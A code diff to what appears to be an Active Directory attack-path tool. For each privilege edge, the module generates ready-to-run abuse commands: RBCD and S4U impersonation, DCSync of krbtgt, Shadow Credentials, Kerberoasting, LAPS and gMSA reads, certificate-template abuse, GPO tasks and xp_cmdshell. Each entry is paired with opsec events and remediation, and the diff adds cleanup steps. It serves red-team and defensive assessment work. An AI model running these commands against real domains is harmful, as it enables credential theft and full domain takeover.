@@ -30,6 +30,13 @@ function targetIdentity(tgtName, tgtKind, dom) {
   return stripDomain(tgtName);
 }
 
+function impacketTargetFlag(tgtName, tgtKind, dom) {
+  const id = targetIdentity(tgtName, tgtKind, dom);
+  return ["User", "Group", "Computer", "GMSA"].includes(tgtKind)
+    ? `-target '${id}'`
+    : `-target-dn '${id}'`;
+}
+
 // Names come from the directory, and the commands below are pasted into a shell. Characters that a
 // shell would act on are replaced (PowerShell also takes typographic quotes as quotes, and cmd expands %NAME% inside them), so an object
 // named "WS$(...)" cannot run anything. The $ that ends an account name (WS01$, WS01$@CORP) is
@@ -279,8 +286,9 @@ export const EDGE_INTEL = {
         `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add rbcd '${comp}' '<evilpc$>'\n` +
         `# Step 3: Impersonate Administrator via S4U2Self + S4U2Proxy\n` +
         `impacket-getST -spn 'cifs/${stripDomain(tgtName)}' -impersonate Administrator -dc-ip <dc_ip> '${dom}/<evilpc$>:<evil_pass>'\n` +
-        `# Cleanup: remove the RBCD entry\n` +
-        `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove rbcd '${comp}' '<evilpc$>'`;
+        `# Cleanup: remove the RBCD entry and temporary computer account\n` +
+        `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove rbcd '${comp}' '<evilpc$>'\n` +
+        `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove object 'CN=<evilpc>,CN=Computers,${domainDN(dom)}'`;
     },
     windowsAbuse: ({ tgtName }) =>
       `# Step 1: Create attacker computer (needs ms-DS-MachineAccountQuota > 0)\n` +
@@ -289,8 +297,9 @@ export const EDGE_INTEL = {
       `Set-ADComputer '${stripDomain(tgtName).split('.')[0]}' -PrincipalsAllowedToDelegateToAccount (Get-ADComputer '<evilpc>')\n` +
       `# Step 3: Request an S4U service ticket as Administrator\n` +
       `Rubeus.exe s4u /user:<evilpc$> /rc4:<evilpc_nt> /impersonateuser:Administrator /msdsspn:cifs/${stripDomain(tgtName)} /ptt\n` +
-      `# Cleanup: clear the RBCD attribute\n` +
-      `Set-ADComputer '${stripDomain(tgtName).split('.')[0]}' -Clear PrincipalsAllowedToDelegateToAccount`,
+      `# Cleanup: clear the RBCD attribute and remove the temporary computer account\n` +
+      `Set-ADComputer '${stripDomain(tgtName).split('.')[0]}' -Clear msDS-AllowedToActOnBehalfOfOtherIdentity\n` +
+      `Remove-ADComputer -Identity '<evilpc>' -Confirm:$false`,
     opsec: "Triggers Event ID 4741 (machine account created) + 5136 (msDS-AllowedToActOnBehalfOfOtherIdentity) + 4769 S4U2Proxy.",
     remediation: "Set ms-DS-MachineAccountQuota = 0 and revoke msDS-AllowedToActOnBehalfOfOtherIdentity write ACEs.",
     references: ["BloodHound CE Edge: WriteAccountRestrictions"]
@@ -321,7 +330,10 @@ export const EDGE_INTEL = {
       `krbrelayx.py -hashes :<${srcSam}_nt>\n` +
       `coercer coerce -t ${dc} -l <${srcSam}_host> -u '<user>' -p '<pass>'`,
     windowsAbuse: () =>
-      `Rubeus.exe monitor /interval:5 /nowrap\n# coerce the DC (SpoolSample / PetitPotam), then:\nRubeus.exe ptt /ticket:<dc_tgt>\nlsadump::dcsync /user:krbtgt`,
+      `# Capture incoming TGTs on the unconstrained host\n` +
+      `Rubeus.exe monitor /interval:5 /nowrap\n` +
+      `# Coerce the DC (SpoolSample / PetitPotam), then inject the captured TGT and DCSync\n` +
+      `Rubeus.exe ptt /ticket:<dc_tgt>\nlsadump::dcsync /user:krbtgt`,
     opsec: "Coercion RPC (MS-RPRN / MS-EFSR) from the attacker host, then a DC computer-account TGT forwarded to a non-DC (Event ID 4769 / 4624).",
     remediation: "Remove unconstrained delegation from non-DC accounts and hosts; add Tier-0 accounts to Protected Users; disable the Print Spooler on DCs.",
     references: ["BloodHound CE Edge: CoerceToTGT"]
@@ -334,7 +346,9 @@ export const EDGE_INTEL = {
     linuxAbuse: ({ srcSam, dom }) =>
       `# Authenticate as ${srcSam}; the PAC carries the shadow SID\n` +
       `getTGT.py '${dom}/${srcSam}:<pass>' -dc-ip <dc_ip>`,
-    windowsAbuse: () => `Get-ADObject -SearchBase "CN=Shadow Principal Configuration,CN=Services,$((Get-ADRootDSE).configurationNamingContext)" -Filter * -Properties member,msDS-ShadowPrincipalSid`,
+    windowsAbuse: () =>
+      `# Inspect Shadow Principal mappings in the Configuration partition\n` +
+      `Get-ADObject -SearchBase "CN=Shadow Principal Configuration,CN=Services,$((Get-ADRootDSE).configurationNamingContext)" -Filter * -Properties member,msDS-ShadowPrincipalSid`,
     opsec: "Ordinary logons by the source. The membership does not show in reviews of the privileged group.",
     remediation: "Remove members that are not approved, and use time-limited membership for the rest.",
     references: ["Microsoft [MS-ADTS] 3.1.1.9.2: Privileged Access Management Optional Feature"]
@@ -347,7 +361,9 @@ export const EDGE_INTEL = {
     linuxAbuse: ({ srcSam, dom, dc }) =>
       `# Authenticate as ${srcSam}; the PAC carries the historical SID\n` +
       `nxc smb ${dc} -u '${srcSam}' -p '<pass>' -d ${dom}`,
-    windowsAbuse: ({ srcSam }) => `Get-ADUser '${srcSam}' -Properties sIDHistory`,
+    windowsAbuse: ({ srcSam }) =>
+      `# Inspect sIDHistory on the source account\n` +
+      `Get-ADUser '${srcSam}' -Properties sIDHistory`,
     opsec: "Ordinary logons by the source; no special event beyond normal authentication.",
     remediation: "Clear sIDHistory once a migration is finished and keep SID filtering enabled on trusts.",
     references: ["BloodHound CE Edge: HasSIDHistory"]
@@ -390,8 +406,9 @@ export const EDGE_INTEL = {
           `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add rbcd '${comp}' '<evilpc$>'\n` +
           `# Step 3: Impersonate Administrator to target\n` +
           `impacket-getST -spn 'cifs/${tgtClean}' -impersonate Administrator -dc-ip <dc_ip> '${dom}/<evilpc$>:<evil_pass>'\n` +
-          `# Cleanup: remove the RBCD entry\n` +
-          `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove rbcd '${comp}' '<evilpc$>'`;
+          `# Cleanup: remove the RBCD entry and temporary computer account\n` +
+          `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove rbcd '${comp}' '<evilpc$>'\n` +
+          `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove object 'CN=<evilpc>,CN=Computers,${domainDN(dom)}'`;
       }
       if (tgtKind === "GPO") {
         return `# Push immediate scheduled task to OU computers via GPO\npygpoabuse.py '${dom}/${srcSam}:<pass>' -gpo-id '<gpo_guid>' -powershell`;
@@ -435,8 +452,9 @@ export const EDGE_INTEL = {
           `Set-ADComputer '${stripDomain(tgtName).split('.')[0]}' -PrincipalsAllowedToDelegateToAccount (Get-ADComputer '<evilpc>')\n` +
           `# Step 3: Impersonate Administrator via S4U2Self + S4U2Proxy\n` +
           `Rubeus.exe s4u /user:<evilpc$> /rc4:<evilpc_nt> /impersonateuser:Administrator /msdsspn:cifs/${tgtClean} /ptt\n` +
-          `# Cleanup: clear the RBCD attribute\n` +
-          `Set-ADComputer '${stripDomain(tgtName).split('.')[0]}' -Clear PrincipalsAllowedToDelegateToAccount`;
+          `# Cleanup: clear the RBCD attribute and remove the temporary computer account\n` +
+          `Set-ADComputer '${stripDomain(tgtName).split('.')[0]}' -Clear msDS-AllowedToActOnBehalfOfOtherIdentity\n` +
+          `Remove-ADComputer -Identity '<evilpc>' -Confirm:$false`;
       }
       if (tgtKind === "GPO") {
         return `# Push a scheduled task to linked computers via GPO\nSharpGPOAbuse.exe --AddComputerTask --TaskName Update --Author NT\\SYSTEM --Command cmd.exe --Arguments "/c net localgroup administrators ${srcSam} /add" --GPOName "${tgtClean}"`;
@@ -483,15 +501,32 @@ export const EDGE_INTEL = {
               : tgtKind === "Computer"
                 ? `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add rbcd '${tgtAcct}' '<evilpc$>'`
                 : `certipy shadow auto -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -account '${tgtAcct}'`;
+      const tgtFlag = impacketTargetFlag(tgtName, tgtKind, dom);
+      const cleanup = tgtKind === "Group"
+        ? `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove groupMember '${tgtClean}' '${srcSam}'\n` +
+          `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove genericAll '${tgtAcct}' '${srcSam}'`
+        : tgtKind === "Domain"
+          ? `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove dcsync '${srcSam}'\n` +
+            `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove genericAll '${tgtAcct}' '${srcSam}'`
+          : `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove genericAll '${tgtAcct}' '${srcSam}'`;
       return `# Step 1: Grant GenericAll on target DACL\n` +
         `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add genericAll '${tgtAcct}' '${srcSam}'\n` +
         `# Or with Impacket:\n` +
-        `impacket-dacledit -action write -rights FullControl -principal '${srcSam}' -target '${tgtAcct}' -dc-host ${dc} '${dom}/${srcSam}:<pass>'\n` +
+        `impacket-dacledit -action write -rights FullControl -principal '${srcSam}' ${tgtFlag} -dc-host ${dc} '${dom}/${srcSam}:<pass>'\n` +
         `# Step 2: Execute target privilege\n${followUp}\n` +
-        `# Cleanup: remove the added GenericAll ACE\n` +
-        `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove genericAll '${tgtAcct}' '${srcSam}'`;
+        `# Cleanup: undo the changes and remove the added GenericAll ACE\n` +
+        cleanup;
     },
-    windowsAbuse: ({ srcSam, tgtName, tgtKind, dom }) => {
+    windowsAbuse: (ctx) => {
+      const { srcSam, tgtName, tgtKind, dom } = ctx;
+      const ov = aclTargetOverride(ctx, true);
+      if (ov) {
+        return `# Step 1: Grant yourself FullControl on the target DACL\n` +
+          `Add-DomainObjectAcl -TargetIdentity '${targetIdentity(tgtName, tgtKind, dom)}' -PrincipalIdentity '${srcSam}' -Rights All\n` +
+          `# Step 2: Abuse that control\n${ov}\n` +
+          `# Cleanup: remove the added ACE\n` +
+          `Remove-DomainObjectAcl -TargetIdentity '${targetIdentity(tgtName, tgtKind, dom)}' -PrincipalIdentity '${srcSam}' -Rights All`;
+      }
       const tgtAcct = targetIdentity(tgtName, tgtKind, dom);
       const tgtClean = stripDomain(tgtName);
       const step2 = tgtKind === "Domain"
@@ -502,12 +537,21 @@ export const EDGE_INTEL = {
             ? `Set-ADComputer '${stripDomain(tgtName).split('.')[0]}' -PrincipalsAllowedToDelegateToAccount (Get-ADComputer '<evilpc>')`
             : tgtKind === "GPO"
               ? `SharpGPOAbuse.exe --AddComputerTask --TaskName Update --Author NT\\SYSTEM --Command cmd.exe --Arguments "/c net localgroup administrators ${srcSam} /add" --GPOName "${tgtClean}"`
-              : `Whisker.exe add /target:${tgtAcct}`;
+              : tgtKind === "CertTemplate"
+                ? `Certify.exe request /ca:<ca_fqdn>\\<ca> /template:${tgtClean} /altname:administrator@${dom}`
+                : `Whisker.exe add /target:${tgtAcct}`;
+      const cleanup = tgtKind === "Domain"
+        ? `Remove-DomainObjectAcl -TargetIdentity '${tgtAcct}' -PrincipalIdentity '${srcSam}' -Rights DCSync\n` +
+          `Remove-DomainObjectAcl -TargetIdentity '${tgtAcct}' -PrincipalIdentity '${srcSam}' -Rights All`
+        : tgtKind === "Group"
+          ? `Remove-DomainGroupMember -Identity '${tgtClean}' -Members '${srcSam}'\n` +
+            `Remove-DomainObjectAcl -TargetIdentity '${tgtAcct}' -PrincipalIdentity '${srcSam}' -Rights All`
+          : `Remove-DomainObjectAcl -TargetIdentity '${tgtAcct}' -PrincipalIdentity '${srcSam}' -Rights All`;
       return `# Step 1: Grant yourself FullControl on the target DACL\n` +
         `Add-DomainObjectAcl -TargetIdentity '${tgtAcct}' -PrincipalIdentity '${srcSam}' -Rights All\n` +
         `# Step 2: Abuse that control\n${step2}\n` +
-        `# Cleanup: remove the added ACE\n` +
-        `Remove-DomainObjectAcl -TargetIdentity '${tgtAcct}' -PrincipalIdentity '${srcSam}' -Rights All`;
+        `# Cleanup: undo the changes and remove the added ACE\n` +
+        cleanup;
     },
     opsec: "Triggers Event ID 5136 (ntSecurityDescriptor attribute modified) and Event ID 4670 (Permissions on an object were changed).",
     remediation: "Revoke WriteDacl permission for non-Tier-0 principals and audit AdminSDHolder protected objects.",
@@ -520,15 +564,17 @@ export const EDGE_INTEL = {
     summary: "Permits changing the target object's Owner SID. As object owner, the attacker gains implicit WRITE_DAC rights to assign full control.",
     linuxAbuse: ({ srcSam, tgtName, tgtKind, dom, dc }) => {
       const tgtAcct = targetIdentity(tgtName, tgtKind, dom);
+      const tgtFlag = impacketTargetFlag(tgtName, tgtKind, dom);
       return `# Step 1: Take ownership\n` +
         `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} set owner '${tgtAcct}' '${srcSam}'\n` +
         `# Or with Impacket:\n` +
-        `impacket-owneredit -action write -new-owner '${srcSam}' -target '${tgtAcct}' -dc-host ${dc} '${dom}/${srcSam}:<pass>'\n` +
+        `impacket-owneredit -action write -new-owner '${srcSam}' ${tgtFlag} -dc-host ${dc} '${dom}/${srcSam}:<pass>'\n` +
         `# Step 2: Grant GenericAll & restore owner if needed\n` +
         `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add genericAll '${tgtAcct}' '${srcSam}'\n` +
         `# Or with Impacket:\n` +
-        `impacket-dacledit -action write -rights FullControl -principal '${srcSam}' -target '${tgtAcct}' -dc-host ${dc} '${dom}/${srcSam}:<pass>'\n` +
-        `# Cleanup: restore the original owner\n` +
+        `impacket-dacledit -action write -rights FullControl -principal '${srcSam}' ${tgtFlag} -dc-host ${dc} '${dom}/${srcSam}:<pass>'\n` +
+        `# Cleanup: remove the added GenericAll ACE, then restore the original owner\n` +
+        `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove genericAll '${tgtAcct}' '${srcSam}'\n` +
         `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} set owner '${tgtAcct}' '<original_owner>'`;
     },
     windowsAbuse: ({ srcSam, tgtName, tgtKind, dom }) => {
@@ -537,7 +583,8 @@ export const EDGE_INTEL = {
         `Set-DomainObjectOwner -Identity '${tgtAcct}' -OwnerIdentity '${srcSam}'\n` +
         `# Step 2: Grant FullControl via implicit WRITE_DAC\n` +
         `Add-DomainObjectAcl -TargetIdentity '${tgtAcct}' -PrincipalIdentity '${srcSam}' -Rights All\n` +
-        `# Cleanup: restore the original owner\n` +
+        `# Cleanup: remove the added ACE, then restore the original owner\n` +
+        `Remove-DomainObjectAcl -TargetIdentity '${tgtAcct}' -PrincipalIdentity '${srcSam}' -Rights All\n` +
         `Set-DomainObjectOwner -Identity '${tgtAcct}' -OwnerIdentity '<original_owner>'`;
     },
     opsec: "Emits Event ID 5136 / 4670 when nTSecurityDescriptor Owner changes. High-severity alert on Tier-0 groups, GPOs, or templates.",
@@ -551,10 +598,11 @@ export const EDGE_INTEL = {
     summary: "Principal already owns the target AD object, granting implicit READ_CONTROL and WRITE_DAC rights to modify its permissions regardless of explicit deny ACEs.",
     linuxAbuse: ({ srcSam, tgtName, tgtKind, dom, dc }) => {
       const tgtAcct = targetIdentity(tgtName, tgtKind, dom);
+      const tgtFlag = impacketTargetFlag(tgtName, tgtKind, dom);
       return `# Grant yourself FullControl using implicit owner WRITE_DAC\n` +
         `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add genericAll '${tgtAcct}' '${srcSam}'\n` +
         `# Or with Impacket:\n` +
-        `impacket-dacledit -action write -rights FullControl -principal '${srcSam}' -target '${tgtAcct}' -dc-host ${dc} '${dom}/${srcSam}:<pass>'\n` +
+        `impacket-dacledit -action write -rights FullControl -principal '${srcSam}' ${tgtFlag} -dc-host ${dc} '${dom}/${srcSam}:<pass>'\n` +
         `# Cleanup: remove the added GenericAll ACE\n` +
         `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove genericAll '${tgtAcct}' '${srcSam}'`;
     },
@@ -610,8 +658,9 @@ export const EDGE_INTEL = {
           `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} add rbcd '${computerSam(tgtName)}' '<evilpc$>'\n` +
           `# Step 3: Impersonate Administrator via S4U2Self + S4U2Proxy\n` +
           `impacket-getST -spn 'cifs/${tgtClean}' -impersonate Administrator -dc-ip <dc_ip> '${dom}/<evilpc$>:<evil_pass>'\n` +
-          `# Cleanup: remove the RBCD entry\n` +
-          `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove rbcd '${computerSam(tgtName)}' '<evilpc$>'`;
+          `# Cleanup: remove the RBCD entry and temporary computer account\n` +
+          `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove rbcd '${computerSam(tgtName)}' '<evilpc$>'\n` +
+          `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} remove object 'CN=<evilpc>,CN=Computers,${domainDN(dom)}'`;
       }
       return `# Option A (stealthy): Shadow Credentials (PKINIT)\n` +
         `certipy shadow auto -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -account '${tgtClean}'\n` +
@@ -634,8 +683,9 @@ export const EDGE_INTEL = {
           `Set-ADComputer '${stripDomain(tgtName).split('.')[0]}' -PrincipalsAllowedToDelegateToAccount (Get-ADComputer '<evilpc>')\n` +
           `# Step 3: Impersonate Administrator via S4U2Self + S4U2Proxy\n` +
           `Rubeus.exe s4u /user:<evilpc$> /rc4:<evilpc_nt> /impersonateuser:Administrator /msdsspn:cifs/${tgtClean} /ptt\n` +
-          `# Cleanup: clear the RBCD attribute\n` +
-          `Set-ADComputer '${stripDomain(tgtName).split('.')[0]}' -Clear PrincipalsAllowedToDelegateToAccount`;
+          `# Cleanup: clear the RBCD attribute and remove the temporary computer account\n` +
+          `Set-ADComputer '${stripDomain(tgtName).split('.')[0]}' -Clear msDS-AllowedToActOnBehalfOfOtherIdentity\n` +
+          `Remove-ADComputer -Identity '<evilpc>' -Confirm:$false`;
       }
       if (tgtKind === "Domain") {
         return `# Grant DCSync on domain root\nAdd-DomainObjectAcl -TargetIdentity '${domainDN(dom)}' -PrincipalIdentity '${srcSam}' -Rights DCSync\nlsadump::dcsync /domain:${dom} /user:krbtgt\n# Cleanup: remove the added DCSync ACE\nRemove-DomainObjectAcl -TargetIdentity '${domainDN(dom)}' -PrincipalIdentity '${srcSam}' -Rights DCSync`;
@@ -689,8 +739,10 @@ export const EDGE_INTEL = {
     mitre: "T1098.005 (Device / KeyCredentialLink Registration)",
     summary: "Allows writing an X.509 certificate public key to msDS-KeyCredentialLink to authenticate via Kerberos PKINIT and extract the NT hash without changing the password.",
     linuxAbuse: ({ srcSam, tgtName, tgtKind, dom }) =>
+      `# Add a Shadow Credential key to authenticate via PKINIT\n` +
       `certipy shadow auto -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -account '${tgtKind === "Computer" ? computerSam(tgtName) : stripDomain(tgtName)}'`,
     windowsAbuse: ({ tgtName }) =>
+      `# Add a Shadow Credential key via Whisker\n` +
       `Whisker.exe add /target:${stripDomain(tgtName)}`,
     opsec: "Preserves the user's password (stealthy), but logs Event ID 5136 on msDS-KeyCredentialLink and Event ID 4768 PKINIT TGT issuance.",
     remediation: "Remove WriteProperty(msDS-KeyCredentialLink) ACE from non-Tier-0 accounts.",
@@ -702,8 +754,10 @@ export const EDGE_INTEL = {
     mitre: "T1558.003 (Targeted Kerberoasting)",
     summary: "Permits writing servicePrincipalName onto a user account, making it Kerberoastable to extract an offline-crackable TGS hash.",
     linuxAbuse: ({ srcSam, tgtName, dom }) =>
+      `# Set a temporary SPN and request a Kerberoastable TGS\n` +
       `targetedKerberoast.py -d ${dom} -u '${srcSam}' -p '<pass>' --dc-ip <dc_ip> --request-user '${stripDomain(tgtName)}'`,
     windowsAbuse: ({ tgtName }) =>
+      `# Set a temporary SPN and request a TGS via Rubeus\n` +
       `Set-DomainObject -Identity '${stripDomain(tgtName)}' -Set @{serviceprincipalname='http/fake'}\nRubeus.exe kerberoast /user:${stripDomain(tgtName)} /nowrap`,
     opsec: "Triggers Event ID 5136 (servicePrincipalName modified) + Event ID 4769 (TGS service ticket request).",
     remediation: "Remove WriteProperty(servicePrincipalName) ACE and enforce AES-only Kerberos + 25+ char service passwords.",
@@ -729,6 +783,7 @@ export const EDGE_INTEL = {
     mitre: "T1558 / T1003 (gMSA Managed Password Retrieval)",
     summary: "Controlling principal is listed in PrincipalsAllowedToRetrieveManagedPassword and can read the gMSA NT hash directly over LDAP/LDAPS.",
     linuxAbuse: ({ srcSam, tgtName, dom, dc }) =>
+      `# Read gMSA managed password hashes via NetExec\n` +
       `nxc ldap ${dc} -u '${srcSam}' -p '<pass>' --gmsa\n` +
       `# Or extract directly:\nbloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} get object '${stripDomain(tgtName)}' --attr msDS-ManagedPassword`,
     windowsAbuse: ({ tgtName }) =>
@@ -749,6 +804,7 @@ export const EDGE_INTEL = {
       `# 2. set msDS-ManagedAccountPrecededByLink=<target DN> and msDS-DelegatedMSAState=2\n` +
       `# 3. request a service ticket for the dMSA; its PAC carries the target's groups`,
     windowsAbuse: ({ dom }) =>
+      `# Create a dMSA, link the target account, and request a dMSA service ticket\n` +
       `New-ADServiceAccount -Name kad_dmsa -DNSHostName kad_dmsa.${dom} -CreateDelegatedServiceAccount -Path '<OU DN>'\n` +
       `Set-ADServiceAccount kad_dmsa -Replace @{'msDS-ManagedAccountPrecededByLink'='<target DN>';'msDS-DelegatedMSAState'=2}\n` +
       `Rubeus.exe asktgs /targetuser:kad_dmsa$ /service:krbtgt/${dom} /dmsa /opsec /ptt /nowrap /ticket:<TGT>`,
@@ -763,12 +819,14 @@ export const EDGE_INTEL = {
     summary: "Principal holds control rights over ms-Mcs-AdmPwd or msLAPS-Password on the target computer, exposing local Administrator credentials.",
     linuxAbuse: ({ srcSam, tgtName, dom, dc }) => {
       const shortHost = samFromPrincipal(tgtName).split(".")[0];
-      return `nxc smb ${stripDomain(tgtName)} -u '${srcSam}' -p '<pass>' --laps\n` +
+      return `# Read LAPS local administrator password\n` +
+        `nxc smb ${stripDomain(tgtName)} -u '${srcSam}' -p '<pass>' --laps\n` +
         `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} get object '${computerSam(tgtName)}' --attr ms-Mcs-AdmPwd,msLAPS-Password\n` +
         `# Or with Impacket:\n` +
         `impacket-GetLAPSPassword -computer '${shortHost}' -dc-host ${dc} '${dom}/${srcSam}:<pass>'`;
     },
     windowsAbuse: ({ tgtName }) =>
+      `# Read LAPS password via PowerShell\n` +
       `Get-AdmPwdPassword -ComputerName '${stripDomain(tgtName)}'`,
     opsec: "Triggers Event ID 4662 on ms-Mcs-AdmPwd read (when SACL auditing is configured).",
     remediation: "Enable Windows LAPS encryption (AD-backed) and restrict LAPS read ACEs strictly to authorized Tier-specific support groups.",
@@ -780,8 +838,10 @@ export const EDGE_INTEL = {
     mitre: "T1558 / T1134.001 (S4U2Self / S4U2Proxy Constrained Delegation)",
     summary: "Principal is trusted for Kerberos Constrained Delegation (msDS-AllowedToDelegateTo) and can request service tickets impersonating Administrator to delegated services.",
     linuxAbuse: ({ srcSam, tgtName, dom }) =>
+      `# Request an S4U service ticket impersonating Administrator\n` +
       `impacket-getST -spn 'cifs/${stripDomain(tgtName)}' -impersonate Administrator -dc-ip <dc_ip> '${dom}/${srcSam}:<pass>'`,
     windowsAbuse: ({ srcSam, tgtName }) =>
+      `# Request an S4U service ticket via Rubeus\n` +
       `Rubeus.exe s4u /user:${srcSam} /rc4:<nt_hash> /impersonateuser:Administrator /msdsspn:cifs/${stripDomain(tgtName)} /ptt`,
     opsec: "Generates Event ID 4769 S4U2Proxy service ticket requests impersonating Domain Admin from non-standard hosts.",
     remediation: "Remove unnecessary constrained delegation SPNs and set 'Account is sensitive and cannot be delegated' on all Tier-0 principals.",
@@ -793,8 +853,10 @@ export const EDGE_INTEL = {
     mitre: "T1558 (Resource-Based Constrained Delegation)",
     summary: "Account is authorized in target computer's msDS-AllowedToActOnBehalfOfOtherIdentity attribute to perform S4U2Self + S4U2Proxy impersonation against the host.",
     linuxAbuse: ({ srcSam, tgtName, dom }) =>
+      `# Impersonate Administrator via S4U2Self + S4U2Proxy (RBCD)\n` +
       `impacket-getST -spn 'cifs/${stripDomain(tgtName)}' -impersonate Administrator -dc-ip <dc_ip> '${dom}/${srcSam}:<pass>'`,
     windowsAbuse: ({ srcSam, tgtName }) =>
+      `# Request an S4U service ticket via Rubeus\n` +
       `Rubeus.exe s4u /user:${srcSam} /rc4:<nt_hash> /impersonateuser:Administrator /msdsspn:cifs/${stripDomain(tgtName)} /ptt`,
     opsec: "Triggers Event ID 4769 S4U2Proxy ticket issuance for target computer SPN.",
     remediation: "Clear unauthorized principals from msDS-AllowedToActOnBehalfOfOtherIdentity and set ms-DS-MachineAccountQuota = 0.",
@@ -893,6 +955,7 @@ export const EDGE_INTEL = {
         `certipy template -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -template '${tpl}' -write-configuration ${tpl}.json`;
     },
     windowsAbuse: () =>
+      `# Convert the template to ESC1, enroll, then restore original flags\n` +
       `Modify template msPKI-Certificate-Name-Flag via AD PowerShell/StandIn, request cert with Certify.exe, then restore original template flags.`,
     opsec: "Triggers Event ID 5136 inside CN=Certificate Templates,CN=Public Key Services,CN=Configuration.",
     remediation: "Remove non-Tier-0 write ACEs from Certificate Template objects.",
@@ -904,9 +967,12 @@ export const EDGE_INTEL = {
     mitre: "T1649 (EDITF_ATTRIBUTESUBJECTALTNAME2 on CA - ESC6)",
     summary: "Enterprise CA enforces EDITF_ATTRIBUTESUBJECTALTNAME2, allowing requesters on any auth-enabled template to supply an arbitrary SAN.",
     linuxAbuse: ({ srcSam, tgtName, dom }) =>
+      `# Request a User certificate with an Administrator SAN\n` +
       `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -template User -upn 'administrator@${dom}'\n` +
+      `# Authenticate with the issued certificate\n` +
       `certipy auth -pfx administrator.pfx -dc-ip <dc_ip>`,
     windowsAbuse: ({ tgtName }) =>
+      `# Request a User certificate with an Administrator SAN\n` +
       `Certify.exe request /ca:<ca_fqdn>\\${stripDomain(tgtName)} /template:User /altname:administrator`,
     opsec: "CA request logs SAN extension (Event IDs 4886/4887) + PKINIT TGT (4768).",
     remediation: "Disable flag on CA: certutil -config - -setreg policy\\EditFlags -EDITF_ATTRIBUTESUBJECTALTNAME2 && net stop certsvc && net start certsvc",
@@ -927,9 +993,11 @@ export const EDGE_INTEL = {
       `certipy ca -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -issue-request <request_id>\n` +
       `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -retrieve <request_id>\n` +
       `certipy auth -pfx administrator.pfx -dc-ip <dc_ip>\n` +
-      `# Cleanup: remove temporary CA officer\n` +
+      `# Cleanup: disable SubCA template and remove temporary CA officer\n` +
+      `certipy ca -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -disable-template SubCA\n` +
       `certipy ca -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -remove-officer '${srcSam}'`,
     windowsAbuse: ({ tgtName }) =>
+      `# Enable EDITF_ATTRIBUTESUBJECTALTNAME2 on the CA\n` +
       `certutil -config <ca_fqdn>\\${stripDomain(tgtName)} -setreg policy\\EditFlags +EDITF_ATTRIBUTESUBJECTALTNAME2`,
     opsec: "Triggers CA configuration change Event IDs 4890 / 4899 and high-risk officer role grants.",
     remediation: "Remove ManageCA and ManageCertificates permissions from non-Tier-0 CA Administrator groups.",
@@ -941,10 +1009,12 @@ export const EDGE_INTEL = {
     mitre: "T1059 / T1021 (MSSQL Command Execution)",
     summary: "Principal holds sysadmin or administrative SQL privileges on the target database instance.",
     linuxAbuse: ({ srcSam, tgtName, dom }) =>
+      `# Enable xp_cmdshell and execute a command via MSSQL\n` +
       `impacket-mssqlclient '${dom}/${srcSam}:<pass>'@${stripDomain(tgtName)} -windows-auth -command enable_xp_cmdshell\n` +
       `impacket-mssqlclient '${dom}/${srcSam}:<pass>'@${stripDomain(tgtName)} -windows-auth -command "xp_cmdshell whoami"\n` +
       `nxc mssql ${stripDomain(tgtName)} -u '${srcSam}' -p '<pass>' -x whoami`,
     windowsAbuse: ({ tgtName }) =>
+      `# Enable xp_cmdshell and execute a command via Invoke-Sqlcmd\n` +
       `Invoke-Sqlcmd -ServerInstance '${stripDomain(tgtName)}' -Query "EXEC sp_configure 'show advanced options', 1; RECONFIGURE; EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE; EXEC xp_cmdshell 'whoami'"`,
     opsec: "Modifying sp_configure xp_cmdshell logs SQL Server configuration change messages and spawns child cmd.exe under sqlservr.exe.",
     remediation: "Remove broad domain accounts/groups from SQL sysadmin role and run SQL services under isolated gMSA accounts.",
@@ -961,6 +1031,7 @@ export const EDGE_INTEL = {
       `# Terminal 2: Coerce Domain Controller authentication\n` +
